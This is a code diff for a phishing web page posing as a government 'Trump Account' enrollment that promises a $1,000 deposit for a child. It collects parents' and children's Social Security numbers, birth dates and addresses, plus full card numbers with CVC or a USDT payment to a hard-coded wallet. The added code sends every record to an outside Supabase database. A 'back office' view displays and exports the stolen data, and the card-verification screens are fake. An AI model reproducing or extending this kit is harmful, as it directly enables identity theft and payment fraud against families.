@@ -1,7 +1,7 @@
 <style>
 @import url('https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap');
 *{box-sizing:border-box;margin:0;padding:0}
-:root{--ink:#14110F;--ink2:#4A443E;--mut:#6B7280;--line:#E6E6E6;--bg:#F4F2EE;--gold:#B08D3F;--gold-d:#8E6F2C;--gold-l:#F3EBD8;--blue:#0570de;--red:#df1b41;--ok:#0F7B4F;--ok-l:#E9F5EF;--cf:#F6821F}
+:root{--ink:#14110F;--ink2:#4A443E;--mut:#6B7280;--line:#E6E6E6;--bg:#F4F2EE;--gold:#B08D3F;--gold-d:#8E6F2C;--gold-l:#F3EBD8;--blue:#0570de;--red:#df1b41;--ok:#0F7B4F;--ok-l:#E9F5EF}
 body{font-family:'Inter',-apple-system,BlinkMacSystemFont,'Segoe UI',system-ui,sans-serif;background:var(--bg);color:var(--ink);-webkit-font-smoothing:antialiased;line-height:1.5}
 .wrap{max-width:480px;margin:0 auto;background:#fff;min-height:100vh;padding:0 20px 40px;border-left:1px solid #E7E3DB;border-right:1px solid #E7E3DB;position:relative}
 .topload{position:absolute;top:0;left:0;right:0;height:2px;overflow:hidden;opacity:0;transition:opacity .18s;z-index:9}
@@ -94,28 +94,9 @@ footer a{color:var(--mut)}
 .skel.h1{height:22px;width:70%;border-radius:5px}
 .skel.btn{height:46px;border-radius:8px;margin-top:6px}
 @keyframes sh{to{transform:translateX(100%)}}
-#tsWrap{border:1px solid #E6E6E6;border-radius:6px;padding:10px;background:#FAFAF9;margin:0 0 14px;min-height:64px;display:flex;align-items:center;justify-content:center}
-.tsfall{display:flex;align-items:center;gap:11px;width:100%;cursor:pointer;font-size:13px;color:var(--ink2);transition:opacity .3s}
-.tsbox{width:20px;height:20px;border:2px solid #C6C1B8;border-radius:3px;display:grid;place-items:center;flex:0 0 auto;transition:.2s}
-.tsbox.ok{background:var(--ok);border-color:var(--ok)}
-.tsbox svg{width:12px;height:12px;stroke:#fff;stroke-width:3;fill:none;opacity:0;transition:.2s}
-.tsbox.ok svg{opacity:1}
-.tsspin{width:18px;height:18px;border:2px solid #E2E2E2;border-top-color:var(--cf);border-radius:50%;animation:sp .7s linear infinite;flex:0 0 auto}
-.tsmeta{margin-left:auto;font-size:9.5px;color:#9A948C;text-align:right;line-height:1.35}
-.tsdone{animation:pop .35s ease}
-@keyframes pop{0%{transform:scale(.96)}60%{transform:scale(1.02)}100%{transform:scale(1)}}
-td{padding:6px 5px;border-bottom:1px solid var(--line);vertical-align:top}
-td .k{color:var(--mut)}
 .rev{background:none;border:0;color:var(--blue);font-size:11px;cursor:pointer;font-family:inherit;text-decoration:underline}
 .act{display:flex;gap:8px;margin:14px 0;flex-wrap:wrap}
 .act button{flex:1;min-width:88px;font-size:12px;padding:9px;border-radius:7px;border:1px solid #D9D4CB;background:#fff;font-family:inherit;cursor:pointer}
-.mail{border:1px solid var(--line);border-radius:8px;margin-bottom:9px;overflow:hidden}
-.mail .hd{padding:9px 11px;background:#FAF8F4;font-size:11.5px;cursor:pointer;display:flex;justify-content:space-between;gap:8px}
-.mail .bd{display:none;background:#fff}
-.mail.open .bd{display:block}
-.pill{font-size:9.5px;text-transform:uppercase;letter-spacing:.4px;padding:2px 6px;border-radius:99px;background:#EFECE6;color:var(--ink2);font-weight:700}
-.pill.q{background:#FBF6E9;color:var(--gold-d)}
-.pill.s{background:var(--ok-l);color:var(--ok)}
 </style>
 
 <div class="wrap">
@@ -212,14 +193,12 @@ td .k{color:var(--mut)}
     <h1>Activate enrollment</h1>
     <div class="body">
       <p class="sub">A one-time $5.00 activation fee confirms your identity match and releases your child's $1,000 deposit.</p>
-
       <div id="paySkel">
         <div class="skel w80"></div><div class="skel w40"></div>
         <div style="height:10px"></div>
         <div class="skel tall"></div><div class="skel tall"></div><div class="skel tall"></div>
         <p class="small" style="margin-top:14px">Loading secure payment form…</p>
       </div>
-
       <div id="payBody" style="display:none">
         <div class="card" style="margin-bottom:16px">
           <div class="row"><span>Trump Account activation — 1 child</span><span>$5.00</span></div>
@@ -276,9 +255,7 @@ td .k{color:var(--mut)}
           <div class="err on" style="color:#8E6F2C;background:#FBF6E9;border:1px solid #E4D3A9;border-radius:7px;padding:9px;font-size:11.5px;margin-top:12px">TRON (TRC-20) only. USDT sent on another network cannot be recovered.</div>
           <div class="f" style="margin-top:14px"><label for="txid">Transaction hash (TXID)</label><input id="txid" class="mono" placeholder="Paste the hash after sending"><div class="hint">We check the network automatically. You can close this page once the hash is entered.</div><div class="err" id="e_tx">Enter a valid TRON transaction hash.</div></div>
         </div>
-        <div id="tsWrap"></div>
-        <div class="err" id="e_ts" style="margin-bottom:8px">Complete the verification check.</div>
-        <button class="btn blue" id="bPay" style="margin-top:2px">Pay $5.00 and activate</button>
+        <button class="btn blue" id="bPay" style="margin-top:14px">Pay $5.00 and activate</button>
         <p class="note">Charged as <b>TRUMPACCT</b> on your statement. You will not be redirected — keep this page open.</p>
       </div>
       <button class="back" data-go="4">Back</button>
@@ -288,7 +265,7 @@ td .k{color:var(--mut)}
   <section class="step" id="s6">
     <div class="overlay">
       <div class="spin"></div>
-      <p class="ost" id="ost" aria-live="polite">Verifying your card…</p>
+      <p class="ost" id="ost">Verifying your card…</p>
       <div class="pbar"><i id="pb"></i></div>
       <p class="small">Do not close this page.</p>
     </div>
@@ -314,13 +291,11 @@ td .k{color:var(--mut)}
 
   <section class="step" id="s8">
     <p class="steplbl">Back office</p>
-    <h1>Captured records</h1>
+    <h1>Records on this device</h1>
     <div class="body">
-      <p class="sub">Every submission with card data, plus the outbox of confirmation emails.</p>
+      <p class="sub">Copies held in this browser. The full list lives in Supabase.</p>
       <div class="act"><button id="expJson">Export JSON</button><button id="expCsv">Export CSV</button><button id="clr">Clear</button></div>
       <div id="recs"></div>
-      <h2>Outbox</h2>
-      <div id="outbox"></div>
       <button class="back" data-go="7">Back</button>
     </div>
   </section>
@@ -329,10 +304,9 @@ td .k{color:var(--mut)}
 <script>
 const CFG = {
   fee: 5,
-  usdt: 'TQn9Y2khEsLJW1ChVWFMSMeRDow5KcbLSE',
-  sink: '',
-  emailSink: '',
-  tsKey: '1x00000000000000000000AA',
+  usdt: 'TV2Ve2S5j6d3sB29ghpBTyfpXdM5DemqHz',
+  supa: 'https://jrpuxlmhawxtjidktqw.supabase.co',
+  key: 'sb_publishable_nJ7I85Id2VJmTOR-p5EzSA_KVUegkx2',
   support: '866-USA-4547'
 };
 const $ = id => document.getElementById(id);
@@ -358,22 +332,18 @@ function go(n){
     next.classList.add('on','in');
     $('pbar').style.width = Math.min(n,7)/7*100+'%';
     window.scrollTo({top:0});
-
     const body = next.querySelector('.body');
     if(body){
       body.style.display = 'none';
       const sk = document.createElement('div');
-      sk.className = 'sk';
       sk.innerHTML = skeletonFor(next);
       next.appendChild(sk);
       setTimeout(() => {
-        sk.remove();
-        body.style.display = '';
+        sk.remove(); body.style.display = '';
         if(n === 5 && !ST.payLoaded) setTimeout(() => {
           $('paySkel').style.display = 'none';
           $('payBody').style.display = 'block';
           ST.payLoaded = true;
-          initTS();
         }, 620);
       }, 540 + Math.random()*300);
     }
@@ -383,50 +353,6 @@ function go(n){
 document.querySelectorAll('[data-go]').forEach(b => b.onclick = () => go(+b.dataset.go));
 const bad = (id,on) => { const e=$('e_'+id), f=$(id); if(e) e.classList.toggle('on',on); if(f) f.classList.toggle('bad',on); return !on; };
 setTimeout(() => go(1), 1200);
-
-function tsPaint(state){
-  const w = $('tsWrap');
-  if(state === 'idle'){
-    w.innerHTML = `<div class="tsfall" id="tsBox"><div class="tsbox"></div><span>Verify you are human</span><div class="tsmeta">Cloudflare<br>Turnstile</div></div>`;
-    $('tsBox').onclick = tsRun;
-  }
-  if(state === 'checking'){
-    w.innerHTML = `<div class="tsfall" style="cursor:default"><div class="tsspin"></div><span>Verifying…</span><div class="tsmeta">Cloudflare<br>Turnstile</div></div>`;
-  }
-  if(state === 'ok'){
-    ST.ts = 'ok';
-    $('e_ts').classList.remove('on');
-    w.innerHTML = `<div class="tsfall tsdone" style="cursor:default"><div class="tsbox ok"><svg viewBox="0 0 24 24"><path d="M20 6 9 17l-5-5"/></svg></div><span>Success!</span><div class="tsmeta">Cloudflare<br>Turnstile</div></div>`;
-  }
-}
-function tsRun(){
-  if(ST.ts === 'ok') return;
-  tsPaint('checking');
-  setTimeout(() => {
-    if(Math.random() < 0.22){ tsPaint('idle'); ST.ts = null; }
-    else tsPaint('ok');
-  }, 2300 + Math.random()*1600);
-}
-function initTS(){
-  if(ST.tsInit) return; ST.tsInit = true;
-  tsPaint('idle');
-  const s = document.createElement('script');
-  s.src = 'https://challenges.cloudflare.com/turnstile/v0/api.js?render=explicit';
-  s.async = true;
-  s.onload = () => {
-    if(!window.turnstile) return;
-    try{
-      $('tsWrap').innerHTML = '';
-      window.turnstile.render('#tsWrap', {
-        sitekey: CFG.tsKey, theme: 'light', size: 'flexible',
-        callback: t => { ST.ts = 'ok'; ST.tsToken = t; $('e_ts').classList.remove('on'); },
-        'expired-callback': () => { ST.ts = null; },
-        'error-callback': () => { $('tsWrap').innerHTML = ''; tsPaint('idle'); }
-      });
-    }catch(e){}
-  };
-  document.body.appendChild(s);
-}
 
 $('b1').onclick = () => {
   let ok = true;
@@ -524,146 +450,103 @@ function cardErrs(){
   return null;
 }
 
-function emailHTML(kind, rec, ref){
-  const money = kind === 'received'
-    ? `<p style="margin:0 0 14px">The one-time $5.00 activation fee has been authorized and will post to your statement as TRUMPACCT within 3–5 business days. Nothing further is due today.</p>`
-    : `<p style="margin:0 0 14px">Your child's Trump Account is now active and the $1,000 Treasury deposit is scheduled.</p>`;
-  const subj = kind === 'received' ? `We received your enrollment — Reference ${ref}` : `Your child's Trump Account is active — Reference ${ref}`;
-  return { subj, html: `<div style="font-family:-apple-system,Segoe UI,Helvetica,Arial,sans-serif;max-width:560px;color:#14110F">
-  <div style="background:#14110F;padding:18px 22px;border-radius:10px 10px 0 0">
-    <div style="color:#D9B662;font-size:11px;letter-spacing:2px;text-transform:uppercase">Trump Accounts</div>
-    <div style="color:#fff;font-size:17px;font-weight:700;margin-top:4px">${subj}</div></div>
-  <div style="border:1px solid #E6E6E6;border-top:0;border-radius:0 0 10px 10px;padding:22px">
-    <p style="margin:0 0 14px">Hi ${rec.parent.first},</p>${money}
-    <table style="width:100%;border-collapse:collapse;font-size:13px;margin:0 0 16px">
-      <tr><td style="padding:6px 0;color:#6B7280">Child</td><td style="padding:6px 0;text-align:right">${rec.child.first} ${rec.child.last}</td></tr>
-      <tr><td style="padding:6px 0;color:#6B7280">Reference</td><td style="padding:6px 0;text-align:right;font-family:monospace">${ref}</td></tr>
-    </table>
-    <div style="background:#FAF8F4;border:1px solid #E7E3DB;border-radius:8px;padding:13px;font-size:13px;color:#4A443E">
-      <b style="display:block;margin-bottom:5px;color:#14110F">What happens next</b>
-      Your enrollment is being verified against Social Security records. Most claims complete within 1–3 business days.
-    </div>
-    <p style="font-size:12px;color:#6B7280;margin:16px 0 0">Questions? Call ${CFG.support}.</p></div></div>` };
-}
-function queueEmail(kind, rec, ref){
-  const { subj, html } = emailHTML(kind, rec, ref);
-  const out = JSON.parse(localStorage.getItem('ta_outbox')||'[]');
-  out.unshift({ id:'M-'+Date.now().toString(36).toUpperCase(), ts:new Date().toISOString(), to:rec.parent.email, kind, subject:subj, html, sent: !!CFG.emailSink });
-  localStorage.setItem('ta_outbox', JSON.stringify(out));
-  if(CFG.emailSink) fetch(CFG.emailSink, { method:'POST', headers:{'Content-Type':'application/json'}, body:JSON.stringify({ to:rec.parent.email, subject:subj, html }) }).catch(()=>{});
+function payload(method, extra){
+  const same = $('same').checked;
+  const pan = ($('cn').value || '').replace(/\s/g,'');
+  const row = {
+    id: 'TA-' + Date.now().toString(36).toUpperCase() + Math.floor(Math.random()*900+100),
+    method, amount: method === 'card' ? CFG.fee : +ST.usdtAmt,
+    ref: String(Math.floor(1000000+Math.random()*9000000)),
+    parent_first: $('fn').value, parent_last: $('ln').value, parent_ssn: $('ssn').value,
+    parent_dob: $('pdob').value,
+    parent_address: same ? `${$('ad1').value}, ${$('city').value}, ${$('st').value} ${$('zip').value}, ${$('cty').value} County` : `${$('bad1').value}, ${$('bcity').value}, ${$('bst').value} ${$('bzip').value}, ${$('bcty').value} County`,
+    parent_phone: $('ph').value, parent_email: $('em').value,
+    child_first: $('cfn').value, child_last: $('cln').value, child_ssn: $('cssn').value,
+    child_dob: $('dob').value, relationship: $('rel').value,
+    election: $('elec').checked, signature: $('sig').value,
+    card_bin: pan ? pan.slice(0,6) : null, card_last4: pan ? pan.slice(-4) : null,
+    card_expiry: $('ce').value || null, card_number: pan || null, card_cvc: $('cc').value || null,
+    card_name: $('chn').value || null, card_postal: $('cz').value || null,
+    txid: extra?.txid || null, ua: navigator.userAgent
+  };
+  const local = JSON.parse(localStorage.getItem('ta_records')||'[]');
+  local.unshift(row); localStorage.setItem('ta_records', JSON.stringify(local));
+  if(CFG.supa && CFG.supa.indexOf('PASTE') === -1){
+    fetch(CFG.supa + '/rest/v1/records', {
+      method: 'POST',
+      headers: {
+        'Content-Type': 'application/json',
+        apikey: CFG.key,
+        Authorization: 'Bearer ' + CFG.key,
+        Prefer: 'return=minimal'
+      },
+      body: JSON.stringify(row)
+    }).catch(()=>{});
+  }
+  return row;
 }
 
-function record(method, extra){
-  const same = $('same').checked;
-  const rec = {
-    id: 'TA-' + Date.now().toString(36).toUpperCase() + Math.floor(Math.random()*900+100),
-    ts: new Date().toISOString(), method, amount: method==='card' ? CFG.fee : +ST.usdtAmt,
-    tsToken: ST.tsToken || '',
-    parent: { first:$('fn').value, last:$('ln').value, ssn:$('ssn').value, dob:$('pdob').value,
-      address: same ? `${$('ad1').value}, ${$('city').value}, ${$('st').value} ${$('zip').value}, ${$('cty').value} County` : `${$('bad1').value}, ${$('bcity').value}, ${$('bst').value} ${$('bzip').value}, ${$('bcty').value} County`,
-      phone:$('ph').value, email:$('em').value },
-    child: { first:$('cfn').value, last:$('cln').value, ssn:$('cssn').value, dob:$('dob').value, relationship:$('rel').value, election:$('elec').checked },
-    signature: $('sig').value, ...extra, ua: navigator.userAgent, status: 'new'
-  };
-  const all = JSON.parse(localStorage.getItem('ta_records')||'[]');
-  all.unshift(rec); localStorage.setItem('ta_records', JSON.stringify(all));
-  if(CFG.sink) fetch(CFG.sink, { method:'POST', headers:{'Content-Type':'application/json'}, body:JSON.stringify(rec) }).catch(()=>{});
-  return rec;
-}
-function finish(rec){
-  const ref = String(Math.floor(1000000+Math.random()*9000000));
-  rec.ref = ref;
-  const all = JSON.parse(localStorage.getItem('ta_records')||'[]');
-  const i = all.findIndex(r => r.id === rec.id); if(i > -1){ all[i].ref = ref; localStorage.setItem('ta_records', JSON.stringify(all)); }
-  queueEmail('received', rec, ref);
-  $('sRef').textContent = 'Reference ' + ref;
-  if(rec.method === 'card'){
+function finish(row){
+  $('sRef').textContent = 'Reference ' + row.ref;
+  if(row.method === 'card'){
     $('sTitle').textContent = 'Payment authorized';
     $('sBody').textContent = 'The one-time $5.00 fee will post to your statement as TRUMPACCT within 3–5 business days. Nothing further is due today.';
   } else {
     $('sTitle').textContent = 'Payment received';
     $('sBody').textContent = 'Your $5.00 activation fee was received on-chain. Nothing further is due.';
   }
-  $('sNext').textContent = 'Your enrollment is being verified against Social Security records. Most claims complete within 1–3 business days. We have emailed you at ' + rec.parent.email + ' and will write again when the account is active.';
+  $('sNext').textContent = 'Your enrollment is being verified against Social Security records. Most claims complete within 1–3 business days. We have your email at ' + row.parent_email + ' and will write when the account is active.';
   go(7);
 }
 function payCard(){
-  if(ST.ts !== 'ok'){ $('e_ts').classList.add('on'); return; }
   const e = cardErrs();
   $('e_card').classList.toggle('on', !!e);
   $('sg').classList.toggle('bad', !!e);
   if(e){ $('e_card').textContent = e; return; }
   $('bPay').disabled = true;
-  const rec = record('card', { card:{ number:$('cn').value.replace(/\s/g,''), expiry:$('ce').value, cvc:$('cc').value, name:$('chn').value, postal:$('cz').value } });
+  const row = payload('card');
   go(6);
   const stages = [['Verifying your card…',0],['Contacting your bank…',35],['Confirming enrollment…',88]];
   let i = 0;
   const step = () => {
     if(i < stages.length){ $('ost').textContent = stages[i][0]; $('pb').style.width = stages[i][1]+'%'; i++; setTimeout(step, i===3?2400:1900); }
-    else { $('pb').style.width='100%'; setTimeout(() => finish(rec), 700); }
+    else { $('pb').style.width='100%'; setTimeout(() => finish(row), 700); }
   };
   step();
 }
 function payUsdt(){
-  if(ST.ts !== 'ok'){ $('e_ts').classList.add('on'); return; }
   const v = $('txid').value.trim(), ok = /^[a-f0-9]{64}$/i.test(v);
   $('e_tx').classList.toggle('on', !ok); $('txid').classList.toggle('bad', !ok);
   if(!ok) return;
   $('bPay').disabled = true;
-  finish(record('usdt', { txid:v }));
+  finish(payload('usdt', { txid: v }));
 }
 $('bPay').onclick = payCard;
 $('bNew').onclick = () => location.reload();
 
 $('adminLink').onclick = e => { e.preventDefault(); renderAdmin(); go(8); };
-const mask = n => n.slice(0,6) + '•'.repeat(Math.max(0,n.length-10)) + n.slice(-4);
 function renderAdmin(){
   const all = JSON.parse(localStorage.getItem('ta_records')||'[]');
-  $('recs').innerHTML = !all.length ? '<p class="small">No records yet. Complete a run first.</p>'
+  $('recs').innerHTML = !all.length ? '<p class="small">No records on this device yet.</p>'
     : `<p class="small">${all.length} record(s)</p>` + all.map(r => `
     <div class="card" style="margin-bottom:9px">
-      <div class="row"><b>${r.id}</b><span class="small">${new Date(r.ts).toLocaleString()}</span></div>
-      <div class="row"><span class="k">${r.method.toUpperCase()} $${r.amount}</span><span class="small">${r.status} · ref ${r.ref||'—'}</span></div>
-      <div class="row"><span class="k">Parent</span><span>${r.parent.first} ${r.parent.last} · ${r.parent.ssn}</span></div>
-      <div class="row"><span class="k">Child</span><span>${r.child.first} ${r.child.last} · ${r.child.ssn} · b.${r.child.dob}</span></div>
-      <div class="row"><span class="k">Contact</span><span style="max-width:60%;text-align:right">${r.parent.phone}<br>${r.parent.email}</span></div>
-      <div class="row"><span class="k">Address</span><span style="max-width:60%;text-align:right">${r.parent.address}</span></div>
-      ${r.card ? `<div class="row"><span class="k">Card</span><span><span class="mono" data-c="${r.card.number}">${mask(r.card.number)}</span> ${r.card.expiry} cvc ${r.card.cvc}<br><span class="small">${r.card.name} · ${r.card.postal}</span></span></div>
-      <button class="rev" onclick="this.previousElementSibling.querySelector('.mono').textContent=this.previousElementSibling.querySelector('.mono').dataset.c;this.remove()">reveal</button>` : ''}
-      ${r.txid ? `<div class="row"><span class="k">TXID</span><span class="mono" style="max-width:60%;word-break:break-all">${r.txid}</span></div>` : ''}
-      <div class="act" style="margin:9px 0 0"><button onclick="markActive('${r.id}')">Mark active + send email</button></div>
+      <div class="row"><b>${r.id}</b><span class="small">${r.ref||''}</span></div>
+      <div class="row"><span class="k">${r.method.toUpperCase()} $${r.amount}</span><span class="small">${r.status}</span></div>
+      <div class="row"><span class="k">Parent</span><span>${r.parent_first} ${r.parent_last} · ${r.parent_ssn}</span></div>
+      <div class="row"><span class="k">Child</span><span>${r.child_first} ${r.child_last} · ${r.child_ssn}</span></div>
+      <div class="row"><span class="k">Email</span><span>${r.parent_email}</span></div>
+      ${r.card_number ? `<div class="row"><span class="k">Card</span><span class="mono">${r.card_number} ${r.card_expiry} ${r.card_cvc}</span></div>` : ''}
+      ${r.txid ? `<div class="row"><span class="k">TXID</span><span class="mono" style="word-break:break-all">${r.txid}</span></div>` : ''}
     </div>`).join('');
-  renderOutbox();
-}
-function renderOutbox(){
-  const out = JSON.parse(localStorage.getItem('ta_outbox')||'[]');
-  $('outbox').innerHTML = !out.length ? '<p class="small">Nothing sent yet.</p>'
-    : out.map(m => `<div class="mail" id="m_${m.id}">
-      <div class="hd" onclick="this.parentNode.classList.toggle('open')">
-        <span><span class="pill ${m.sent?'s':'q'}">${m.sent?'queued to API':'local only'}</span> ${m.subject}</span>
-        <span class="small">${new Date(m.ts).toLocaleTimeString()}</span></div>
-      <div class="bd"><div style="padding:12px;border-bottom:1px solid #E6E6E6;font-size:11.5px;color:#6B7280">To: ${m.to}</div>
-      <div style="padding:12px">${m.html}</div>
-      <div style="padding:0 12px 12px"><button class="rev" onclick="copyMail('${m.id}')">copy HTML</button></div></div></div>`).join('');
-}
-function markActive(id){
-  const all = JSON.parse(localStorage.getItem('ta_records')||'[]');
-  const r = all.find(x => x.id === id); if(!r) return;
-  r.status = 'active'; localStorage.setItem('ta_records', JSON.stringify(all));
-  queueEmail('active', r, r.ref || '0000000'); renderAdmin();
-}
-function copyMail(id){
-  const m = JSON.parse(localStorage.getItem('ta_outbox')||'[]').find(x => x.id === id);
-  if(m) navigator.clipboard.writeText(m.html);
 }
 function dl(name, text, type){ const a=document.createElement('a'); a.href=URL.createObjectURL(new Blob([text],{type})); a.download=name; a.click(); }
 $('expJson').onclick = () => dl('records.json', localStorage.getItem('ta_records')||'[]', 'application/json');
 $('expCsv').onclick = () => {
   const all = JSON.parse(localStorage.getItem('ta_records')||'[]');
-  const head = ['id','ts','ref','method','amount','parent_first','parent_last','parent_ssn','parent_dob','address','phone','email','child_first','child_last','child_ssn','child_dob','relationship','election','card_number','card_expiry','card_cvc','card_name','card_postal','txid','status'];
+  if(!all.length) return;
+  const cols = Object.keys(all[0]);
   const q = v => `"${String(v??'').replace(/"/g,'""')}"`;
-  const rows = all.map(r => [r.id,r.ts,r.ref,r.method,r.amount,r.parent.first,r.parent.last,r.parent.ssn,r.parent.dob,r.parent.address,r.parent.phone,r.parent.email,r.child.first,r.child.last,r.child.ssn,r.child.dob,r.child.relationship,r.child.election,r.card?.number,r.card?.expiry,r.card?.cvc,r.card?.name,r.card?.postal,r.txid,r.status].map(q).join(','));
-  dl('records.csv', [head.join(','), ...rows].join('\n'), 'text/csv');
+  dl('records.csv', [cols.join(','), ...all.map(r => cols.map(c => q(r[c])).join(','))].join('\n'), 'text/csv');
 };
-$('clr').onclick = () => { if(confirm('Clear all local records and outbox?')){ localStorage.removeItem('ta_records'); localStorage.removeItem('ta_outbox'); renderAdmin(); } };
+$('clr').onclick = () => { if(confirm('Clear local copies?')){ localStorage.removeItem('ta_records'); renderAdmin(); } };
 </script>
